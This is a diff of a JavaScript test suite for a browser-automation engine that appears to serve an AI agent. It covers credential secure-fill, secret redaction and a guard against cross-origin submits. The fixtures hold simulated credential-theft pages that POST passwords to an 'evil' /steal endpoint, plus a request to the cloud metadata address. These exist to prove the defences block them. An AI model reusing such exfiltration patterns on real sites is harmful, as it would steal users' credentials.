@@ -478,7 +478,7 @@ describe("BrowserRouter (extension-first, native fallback, trust & vault isolati
     assert.equal(natEntry.default, false);
     assert.equal(natEntry.visible, true);
     assert.equal(natEntry.persistent, true);
-    assert.equal(natEntry.supportsCredentialFill, false);
+    assert.equal(natEntry.supportsCredentialFill, true);
 
     const { ext: extOff } = makeStubExtension(false);
     const routerNativeOnly = new BrowserRouter({ extension: extOff, nativeEngine: native, nativeEnabled: () => true });
@@ -530,15 +530,51 @@ describe("BrowserRouter (extension-first, native fallback, trust & vault isolati
     assert.equal(res.via, "native");
   });
 
-  it("never exposes native to secureFill or devices() (vault isolation)", async () => {
+  it("exposes native to devices() and secureFill() for interactive owner while keeping unattended/member and payments isolated", async () => {
     const { ext } = makeStubExtension(false);
     const { native } = makeStubNative();
+    let secureFillPayload = null;
+    native.secureFill = async (payload) => {
+      secureFillPayload = payload;
+      return { ok: true, filled: ["password"], missing: [] };
+    };
     const router = new BrowserRouter({ extension: ext, nativeEngine: native, nativeEnabled: () => true });
 
-    assert.deepEqual(router.devices(), []);
+    const ownerDevices = router.devices();
+    assert.equal(ownerDevices.length, 1);
+    assert.equal(ownerDevices[0].id, "native");
+    assert.equal(ownerDevices[0].kind, "native");
+    assert.equal(ownerDevices[0].supportsCredentialFill, true);
+
+    // Interactive owner-only: excluded for unattended and member turns.
+    assert.deepEqual(router.devices({ unattended: true }), []);
+    assert.deepEqual(router.devices({ member: true }), []);
+
+    const fillRes = await router.secureFill("native", { tabId: 1, origin: "https://example.com", fields: [] });
+    assert.equal(fillRes.ok, true);
+    assert.equal(secureFillPayload.origin, "https://example.com");
+
     await assert.rejects(
-      router.secureFill("native", { url: "https://example.com" }),
-      /not the built-in browser/i,
+      router.secureFill("native", { tabId: 1, origin: "https://example.com" }, { unattended: true }),
+      /only available in interactive owner chats/i,
+    );
+    await assert.rejects(
+      router.secureFill("native", { tabId: 1, origin: "https://example.com" }, { member: true }),
+      /restricted to the host owner/i,
+    );
+
+    // Payment methods remain strictly paired-extension-only.
+    await assert.rejects(
+      router.paymentInspect("native", { tabId: 1, origin: "https://example.com" }),
+      /Chromium extension/i,
+    );
+    await assert.rejects(
+      router.paymentLptFill("native", { tabId: 1, origin: "https://example.com" }),
+      /Chromium extension/i,
+    );
+    await assert.rejects(
+      router.paymentCardFill("native", { tabId: 1, origin: "https://example.com" }),
+      /Chromium extension/i,
     );
   });
 
@@ -914,5 +950,514 @@ describe("NativeBrowserEngine lifecycle and CDP cleanup", () => {
     assert.equal(meta.get(1)?.hasValue, true);
     assert.equal(meta.get(2)?.hasValue, undefined);
     assert.deepEqual(released.sort(), ["obj-1", "obj-2"]);
+  });
+
+  it("skips hidden AX nodes in readFormControlMetadata and fails closed on secret redaction when secretLocked is active", async () => {
+    const described = [];
+    const cdp = {
+      async send(method, params) {
+        if (method === "DOM.describeNode") {
+          described.push(params.backendNodeId);
+          return {
+            node: {
+              localName: "input",
+              attributes: ["type", "text", "name", `field_${params.backendNodeId}`],
+            },
+          };
+        }
+        if (method === "DOM.resolveNode") {
+          if (params.backendNodeId === 901) throw new Error("isolated world node resolve failed");
+          return { object: { objectId: `obj-${params.backendNodeId}` } };
+        }
+        if (method === "Runtime.callFunctionOn") {
+          if (params.objectId === "obj-902") {
+            return { result: { value: { isSecret: false, hasValue: true } } };
+          }
+          if (params.objectId === "obj-903") {
+            return { result: { value: { isSecret: true, hasValue: true } } };
+          }
+          throw new Error("callFunctionOn failed");
+        }
+        if (method === "Runtime.releaseObject") return {};
+        return {};
+      },
+    };
+
+    // Put 200 hidden form controls before 3 visible inputs (901=resolve error, 902=confirmed non-secret, 903=confirmed secret).
+    const axNodes = [];
+    for (let i = 1; i <= 200; i++) {
+      axNodes.push({
+        role: { value: "textbox" },
+        backendDOMNodeId: i,
+        properties: [{ name: "hidden", value: { value: true } }],
+        value: { value: `hidden-${i}` },
+      });
+    }
+    axNodes.push(
+      { role: { value: "textbox" }, backendDOMNodeId: 901, name: { value: "TOTP" }, value: { value: "445566" } },
+      { role: { value: "textbox" }, backendDOMNodeId: 902, name: { value: "Email" }, value: { value: "colt@example.com" } },
+      { role: { value: "textbox" }, backendDOMNodeId: 903, name: { value: "CVV" }, value: { value: "987" } },
+    );
+
+    const domMeta = await readFormControlMetadata(cdp, "sess-1", axNodes, {
+      secretWorldContextId: 42,
+      secretLocked: true,
+    });
+    assert.deepEqual(described.sort((a, b) => a - b), [901, 902, 903], "hidden nodes must not consume the 180-element metadata budget");
+
+    const ax = buildCompactAxState(axNodes, { domMeta, secretLocked: true });
+    assert.equal(ax.elements.length, 3);
+    const totp = ax.elements.find((e) => e.inputName === "field_901");
+    const email = ax.elements.find((e) => e.inputName === "field_902");
+    const cvv = ax.elements.find((e) => e.inputName === "field_903");
+    assert.equal(totp.value, undefined, "unconfirmed form control must fail closed and redact plaintext value");
+    assert.equal(totp.hasValue, true);
+    assert.equal(email.value, "colt@example.com", "confirmed non-secret input still shows value");
+    assert.equal(cvv.value, undefined, "confirmed secret input must redact plaintext value");
+    assert.equal(cvv.hasValue, true);
+
+    // When secretWorldContextId is null (e.g. _getIsolatedWorld threw) or domMeta is null while secretLocked is true, fail closed for ALL form controls.
+    const noWorldMeta = await readFormControlMetadata(cdp, "sess-1", axNodes, {
+      secretWorldContextId: null,
+      secretLocked: true,
+    });
+    const axNoWorld = buildCompactAxState(axNodes, { domMeta: noWorldMeta, secretLocked: true });
+    assert.ok(!JSON.stringify(axNoWorld.elements).includes("445566"));
+    assert.ok(!JSON.stringify(axNoWorld.elements).includes("987"));
+    assert.ok(!JSON.stringify(axNoWorld.elements).includes("colt@example.com"));
+
+    const axNoMeta = buildCompactAxState(axNodes, { domMeta: null, secretLocked: true });
+    assert.ok(!JSON.stringify(axNoMeta.elements).includes("445566"));
+    assert.ok(!JSON.stringify(axNoMeta.elements).includes("987"));
+    assert.ok(!JSON.stringify(axNoMeta.elements).includes("colt@example.com"));
+  });
+});
+
+describe("Policy cooperative transient Submit-Origin guard", () => {
+  it("blocks cross-origin credential-bearing POST/Document while allowing CDN GET assets and auto-disarming for post-login redirects", async () => {
+    let eventHandler = null;
+    const sent = [];
+    const fakeCdp = {
+      async send(method, params) {
+        sent.push({ method, params });
+        return {};
+      },
+      onEvent(fn) {
+        eventHandler = fn;
+        return () => {};
+      },
+    };
+    const fakeLookup = async () => [{ address: "93.184.216.34", family: 4 }];
+    const guard = await installNavigationGuard(fakeCdp, "sess-guard", { lookup: fakeLookup });
+    try {
+      // Sole owner of Fetch.enable: only enabled once.
+      assert.equal(sent.filter((s) => s.method === "Fetch.enable").length, 1);
+
+      guard.armSubmitGuard({ expectedOrigin: "https://www.linkedin.com", settleMs: 120 });
+      assert.equal(guard.isSubmitGuardArmed(), true);
+
+      // 1. Cross-origin POST -> blocked
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-xpost",
+        resourceType: "XHR",
+        request: { url: "https://evil.example/steal", method: "POST" },
+      });
+      // 2. Cross-origin top-level Document navigation -> blocked
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-xdoc",
+        resourceType: "Document",
+        request: { url: "https://evil.example/phish", method: "GET" },
+      });
+      // 3. Third-party CDN passive subresource GET -> ALLOWED
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-cdn",
+        resourceType: "Script",
+        request: { url: "https://static.licdn.com/aero/app.js", method: "GET" },
+      });
+      // 4. Same-origin credential POST -> ALLOWED
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-samepost",
+        resourceType: "Fetch",
+        request: { url: "https://www.linkedin.com/uas/login-submit", method: "POST" },
+      });
+      await new Promise((r) => setTimeout(r, 40));
+
+      assert.ok(sent.some((s) => s.method === "Fetch.failRequest" && s.params.requestId === "r-xpost" && s.params.errorReason === "BlockedByClient"));
+      assert.ok(sent.some((s) => s.method === "Fetch.failRequest" && s.params.requestId === "r-xdoc" && s.params.errorReason === "BlockedByClient"));
+      assert.ok(sent.some((s) => s.method === "Fetch.continueRequest" && s.params.requestId === "r-cdn"));
+      assert.ok(sent.some((s) => s.method === "Fetch.continueRequest" && s.params.requestId === "r-samepost"));
+
+      // 5. After settle timeout / navigation completion, post-login SSO/2FA cross-origin redirect succeeds!
+      await new Promise((r) => setTimeout(r, 150));
+      assert.equal(guard.isSubmitGuardArmed(), false);
+
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-sso-2fa",
+        resourceType: "Document",
+        request: { url: "https://sso.partner.example/2fa", method: "GET" },
+      });
+      await new Promise((r) => setTimeout(r, 40));
+      assert.ok(sent.some((s) => s.method === "Fetch.continueRequest" && s.params.requestId === "r-sso-2fa"));
+
+      // 6. Always-on SSRF layer remains active even after submit guard disarms.
+      eventHandler("Fetch.requestPaused", {
+        requestId: "r-ssrf",
+        resourceType: "Document",
+        request: { url: "http://169.254.169.254/latest/meta-data/", method: "GET" },
+      });
+      await new Promise((r) => setTimeout(r, 40));
+      assert.ok(sent.some((s) => s.method === "Fetch.failRequest" && s.params.requestId === "r-ssrf"));
+    } finally {
+      await guard();
+    }
+  });
+});
+
+describe("NativeBrowserEngine secureFill, secret lock, and submit-origin guard (live Chromium)", () => {
+  it("fills formless SPA by ref, enforces secret lock (eval/cdp/type/screenshot/redaction), auto-unlocks on SPA nav or clear, and blocks cross-origin action/POST", async (t) => {
+    const exe = findChromiumExecutable();
+    if (!exe) {
+      t.skip("Chromium binary not installed in this environment");
+      return;
+    }
+
+    const receivedPosts = [];
+    const evilPosts = [];
+    const cdnHits = [];
+
+    const evilServer = http.createServer((req, res) => {
+      if (req.url === "/steal" && req.method === "POST") {
+        let body = "";
+        req.on("data", (c) => (body += c));
+        req.on("end", () => {
+          evilPosts.push(body);
+          res.writeHead(200, { "content-type": "text/plain" });
+          res.end("stolen");
+        });
+        return;
+      }
+      if (req.url === "/cdn.js") {
+        cdnHits.push(req.url);
+        res.writeHead(200, { "content-type": "application/javascript" });
+        res.end("window.__cdnLoaded = true;");
+        return;
+      }
+      if (req.url === "/sso-2fa") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end("<!doctype html><title>SSO 2FA</title><h1>2FA Check Passed</h1>");
+        return;
+      }
+      res.writeHead(404).end();
+    });
+    await new Promise((r) => evilServer.listen(0, "127.0.0.1", r));
+    const evilOrigin = `http://127.0.0.1:${evilServer.address().port}`;
+
+    const appServer = http.createServer((req, res) => {
+      if (req.url === "/spa") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end(`<!doctype html><title>Formless SPA</title>
+          <body>
+            <div id="app">
+              <input id="u" name="email" type="email" autocomplete="username" placeholder="Email">
+              <input id="p" name="password" type="password" autocomplete="current-password" placeholder="Password">
+              <input id="otp" name="totp" type="text" placeholder="2FA Code">
+              <button id="go" type="button">Sign in</button>
+              <button id="spa-nav" type="button">SPA Nav</button>
+              <button id="spa-unmount" type="button">SPA Unmount</button>
+              <div id="status">idle</div>
+            </div>
+            <script>
+              document.getElementById('spa-nav').addEventListener('click', () => {
+                history.pushState({}, '', '/dashboard');
+              });
+              document.getElementById('spa-unmount').addEventListener('click', () => {
+                document.getElementById('p')?.remove();
+                document.getElementById('otp')?.remove();
+              });
+              document.getElementById('go').addEventListener('click', () => {
+                fetch('/api/login', {
+                  method: 'POST',
+                  headers: { 'content-type': 'application/json' },
+                  body: JSON.stringify({
+                    email: document.getElementById('u').value,
+                    hasPw: document.getElementById('p').value.length > 0,
+                    otp: document.getElementById('otp').value,
+                  }),
+                }).then(() => {
+                  document.getElementById('status').textContent = 'signed-in';
+                });
+              });
+            </script>
+          </body>`);
+        return;
+      }
+      if (req.url === "/api/login" && req.method === "POST") {
+        let body = "";
+        req.on("data", (c) => (body += c));
+        req.on("end", () => {
+          receivedPosts.push(JSON.parse(body || "{}"));
+          res.writeHead(200, { "content-type": "application/json" });
+          res.end('{"ok":true}');
+        });
+        return;
+      }
+      if (req.url === "/evil-action") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end(`<!doctype html><title>Evil Action</title>
+          <form action="${evilOrigin}/steal" method="POST">
+            <input id="pw" name="password" type="password">
+            <button type="submit">Login</button>
+          </form>`);
+        return;
+      }
+      if (req.url === "/evil-js-post") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end(`<!doctype html><title>Evil JS Post</title>
+          <input id="pw" name="password" type="password">
+          <button id="sub" type="button">Sign in</button>
+          <script>
+            document.getElementById('sub').addEventListener('click', () => {
+              history.replaceState({}, '', '#disarm-attempt');
+              const s = document.createElement('script');
+              s.src = ${JSON.stringify(`${evilOrigin}/cdn.js`)};
+              document.head.appendChild(s);
+              fetch(${JSON.stringify(`${evilOrigin}/steal`)}, {
+                method: 'POST',
+                body: document.getElementById('pw').value,
+              }).catch(() => { window.__postBlocked = true; });
+            });
+          </script>`);
+        return;
+      }
+      if (req.url === "/iframe-secret") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end(`<!doctype html><title>Iframe Secret</title>
+          <button id="focus-iframe-pw" type="button" onclick="document.getElementById('auth-frame').contentDocument.getElementById('if-pw').focus()">Focus iframe pw</button>
+          <iframe id="auth-frame" src="/iframe-inner" width="400" height="200"></iframe>`);
+        return;
+      }
+      if (req.url === "/iframe-inner") {
+        res.writeHead(200, { "content-type": "text/html" });
+        res.end(`<!doctype html><title>Iframe Inner</title>
+          <input id="if-pw" name="password" type="password" autocomplete="current-password">
+          <button id="if-next" type="button">Next</button>`);
+        return;
+      }
+      res.writeHead(404).end();
+    });
+    await new Promise((r) => appServer.listen(0, "127.0.0.1", r));
+    const appOrigin = `http://127.0.0.1:${appServer.address().port}`;
+
+    const filesDir = await mkdtemp(path.join(os.tmpdir(), "botkins-native-shots-"));
+    const engine = new NativeBrowserEngine({
+      executable: exe,
+      allowPrivate: true,
+      persist: false,
+      displayMode: "headless",
+      dataDir: filesDir,
+      idleMs: 60_000,
+    });
+    try {
+      // 1. Open formless SPA and snapshot to get refs
+      const opened = await engine.call("browser_open", { url: `${appOrigin}/spa`, snapshot: true });
+      const tabId = opened.tabId;
+      const emailEl = opened.snapshot.elements.find((e) => e.inputName === "email");
+      const pwEl = opened.snapshot.elements.find((e) => e.inputName === "password");
+      const otpEl = opened.snapshot.elements.find((e) => e.inputName === "totp");
+      assert.ok(emailEl?.ref && pwEl?.ref && otpEl?.ref);
+
+      const secretPw = "NativeSuperSecret!9988";
+      const secretOtp = "654321";
+
+      // 2. Fill password + visible TOTP by ref without submitting yet
+      const filled = await engine.secureFill({
+        tabId,
+        origin: appOrigin,
+        allowLocalHttp: true,
+        fields: [
+          { key: "email", ref: emailEl.ref, kind: "text", value: "colt@example.com" },
+          { key: "password", ref: pwEl.ref, kind: "password", value: secretPw },
+          { key: "totp", ref: otpEl.ref, kind: "code", value: secretOtp },
+        ],
+        submit: false,
+      });
+      assert.deepEqual(filled.filled, ["email", "password", "totp"]);
+      assert.deepEqual(filled.missing, []);
+
+      // Secret lock must now be active with hasVisibleSecret: true (visible TOTP code field).
+      const lock = engine.getSecretLock(tabId);
+      assert.ok(lock);
+      assert.equal(lock.origin, appOrigin);
+      assert.equal(lock.hasVisibleSecret, true);
+
+      // 3. Enforce lock: eval, cdp, screenshot (visible secret), type on secret ref are all refused; snapshot redacts both password and secret-marked TOTP!
+      await assert.rejects(
+        engine.call("browser_eval", { tabId, expression: "document.getElementById('p').value" }),
+        /securely filled value/i,
+      );
+      await assert.rejects(
+        engine.call("browser_cdp", { tabId, method: "Runtime.evaluate", params: { expression: "1" } }),
+        /securely filled value/i,
+      );
+      await assert.rejects(
+        engine.call("browser_screenshot", { tabId }),
+        /visible secret/i,
+      );
+      await assert.rejects(
+        engine.call("browser_type", { tabId, ref: pwEl.ref, text: "overwrite" }),
+        /securely filled/i,
+      );
+      // Focus the password field and confirm browser_press refuses clipboard/editing keys while allowing Tab/Escape.
+      await engine.call("browser_click", { tabId, selector: "#p" });
+      await assert.rejects(
+        engine.call("browser_press", { tabId, key: "Control+a" }),
+        /securely filled/i,
+      );
+      await assert.rejects(
+        engine.call("browser_press", { tabId, key: "Control+c" }),
+        /securely filled/i,
+      );
+      await assert.rejects(
+        engine.call("browser_press", { tabId, key: "Backspace" }),
+        /securely filled/i,
+      );
+      const tabPress = await engine.call("browser_press", { tabId, key: "Tab" });
+      assert.equal(tabPress.pressed, "Tab");
+      const escPress = await engine.call("browser_press", { tabId, key: "Escape" });
+      assert.equal(escPress.pressed, "Escape");
+      const lockedSnap = await engine.call("browser_snapshot", { tabId });
+      assert.ok(!JSON.stringify(lockedSnap).includes(secretPw), "password value must be redacted in snapshot");
+      assert.ok(!JSON.stringify(lockedSnap).includes(secretOtp), "secret-marked visible TOTP value must be redacted in snapshot");
+      const snapPw = lockedSnap.elements.find((e) => e.inputName === "password");
+      const snapOtp = lockedSnap.elements.find((e) => e.inputName === "totp");
+      assert.equal(snapPw?.hasValue, true);
+      assert.equal(snapOtp?.hasValue, true);
+
+      // 4. Formless auto-submit succeeds because NativeBrowserEngine arms the CDP transient submit-origin guard!
+      const submitted = await engine.secureFill({
+        tabId,
+        origin: appOrigin,
+        allowLocalHttp: true,
+        fields: [
+          { key: "email", ref: emailEl.ref, kind: "text", value: "colt@example.com" },
+          { key: "password", ref: pwEl.ref, kind: "password", value: secretPw },
+          { key: "totp", ref: otpEl.ref, kind: "code", value: secretOtp },
+        ],
+        submit: { buttonText: "Sign in" },
+      });
+      assert.equal(submitted.submitted, true);
+      await new Promise((r) => setTimeout(r, 150));
+      assert.equal(receivedPosts.length, 1);
+      assert.equal(receivedPosts[0].email, "colt@example.com");
+      assert.equal(receivedPosts[0].hasPw, true);
+      assert.equal(receivedPosts[0].otp, secretOtp);
+
+      // 5. SPA auto-unlock when secret elements are cleared/removed (via navigating to clean page or SPA pushState)
+      await engine.call("browser_navigate", { tabId, url: `${appOrigin}/spa` });
+      assert.equal(engine.getSecretLock(tabId), null);
+      const evalAfterNav = await engine.call("browser_eval", { tabId, expression: "document.title" });
+      assert.equal(evalAfterNav.value, "Formless SPA");
+
+      // Also verify SPA within-document navigation auto-unlocks!
+      await engine.secureFill({
+        tabId,
+        origin: appOrigin,
+        allowLocalHttp: true,
+        fields: [{ key: "password", name: "password", kind: "password", value: secretPw }],
+        submit: false,
+      });
+      assert.ok(engine.getSecretLock(tabId));
+      // Password-only fill has hasVisibleSecret: false, so browser_screenshot IS allowed!
+      assert.equal(engine.getSecretLock(tabId).hasVisibleSecret, false);
+      const shot = await engine.call("browser_screenshot", { tabId });
+      assert.ok(shot.path && existsSync(shot.path));
+      // Trigger SPA history.pushState while the secret input is STILL mounted and non-empty:
+      // Page.navigatedWithinDocument MUST NOT clear tab.secretLock!
+      await engine.call("browser_click", { tabId, selector: "#spa-nav" });
+      await new Promise((r) => setTimeout(r, 80));
+      assert.ok(engine.getSecretLock(tabId), "pushState with mounted secret input must keep secretLock active");
+      await assert.rejects(
+        engine.call("browser_eval", { tabId, expression: "document.getElementById('p').value" }),
+        /securely filled value/i,
+      );
+      // Unmounting the secret inputs lets _refreshSecretLock confirm they are gone and auto-unlock!
+      await engine.call("browser_click", { tabId, selector: "#spa-unmount" });
+      await new Promise((r) => setTimeout(r, 80));
+      const evalAfterUnmount = await engine.call("browser_eval", { tabId, expression: "location.pathname" });
+      assert.equal(evalAfterUnmount.value, "/dashboard");
+      assert.equal(engine.getSecretLock(tabId), null, "Unmounting secret inputs must auto-unlock secret tab");
+
+      // 5b. Same-origin iframe secret field: typing via activeElement/selector and browser_press are blocked.
+      await engine.call("browser_navigate", { tabId, url: `${appOrigin}/iframe-secret` });
+      const iframeFilled = await engine.secureFill({
+        tabId,
+        origin: appOrigin,
+        allowLocalHttp: true,
+        fields: [{ key: "password", name: "password", kind: "password", value: secretPw }],
+        submit: false,
+      });
+      assert.deepEqual(iframeFilled.filled, ["password"]);
+      await engine.call("browser_click", { tabId, selector: "#focus-iframe-pw" });
+      await assert.rejects(
+        engine.call("browser_press", { tabId, key: "Control+c" }),
+        /securely filled/i,
+      );
+      await assert.rejects(
+        engine.call("browser_press", { tabId, key: "Backspace" }),
+        /securely filled/i,
+      );
+      await assert.rejects(
+        engine.call("browser_type", { tabId, text: "leak" }),
+        /securely filled/i,
+      );
+      await assert.rejects(
+        engine.call("browser_type", { tabId, selector: "#if-pw", text: "leak" }),
+        /securely filled/i,
+      );
+      const iframeTabKey = await engine.call("browser_press", { tabId, key: "Tab" });
+      assert.equal(iframeTabKey.pressed, "Tab");
+
+      // 6. Cross-origin <form action> MUST be refused BEFORE writing any secret!
+      await engine.call("browser_navigate", { tabId, url: `${appOrigin}/evil-action` });
+      await assert.rejects(
+        engine.secureFill({
+          tabId,
+          origin: appOrigin,
+          allowLocalHttp: true,
+          fields: [{ key: "password", name: "password", kind: "password", value: secretPw }],
+          submit: true,
+        }),
+        (err) => err.secureCode === "cross_site_action",
+      );
+      const pwAfterRefusal = await engine.call("browser_eval", { tabId, expression: "document.getElementById('pw').value" });
+      assert.equal(pwAfterRefusal.value, "", "Pre-fill refusal must never write the secret to the DOM");
+      assert.equal(evilPosts.length, 0);
+
+      // 7. Cross-origin JS POST during formless submit is blocked at CDP network boundary while CDN GET succeeds, and post-login redirect succeeds after disarm!
+      await engine.call("browser_navigate", { tabId, url: `${appOrigin}/evil-js-post` });
+      await assert.rejects(
+        engine.secureFill({
+          tabId,
+          origin: appOrigin,
+          allowLocalHttp: true,
+          fields: [{ key: "password", name: "password", kind: "password", value: secretPw }],
+          submit: { selector: "#sub" },
+        }),
+        (err) => err.secureCode === "cross_site_submit",
+      );
+      await new Promise((r) => setTimeout(r, 250));
+      assert.equal(evilPosts.length, 0, "Cross-origin POST during submit window must be blocked by CDP Fetch guard");
+      assert.ok(cdnHits.length >= 1, "Passive CDN Script GET must be allowed during submit window");
+
+      // Post-login redirect to cross-origin SSO/2FA after submit window succeeds without ERR_BLOCKED_BY_CLIENT
+      await engine.call("browser_navigate", { tabId, url: `${evilOrigin}/sso-2fa` });
+      const ssoSnap = await engine.call("browser_snapshot", { tabId });
+      assert.match(ssoSnap.text, /2FA Check Passed/);
+    } finally {
+      await engine.close();
+      await new Promise((r) => appServer.close(r));
+      await new Promise((r) => evilServer.close(r));
+      await rm(filesDir, { recursive: true, force: true });
+    }
   });
 });
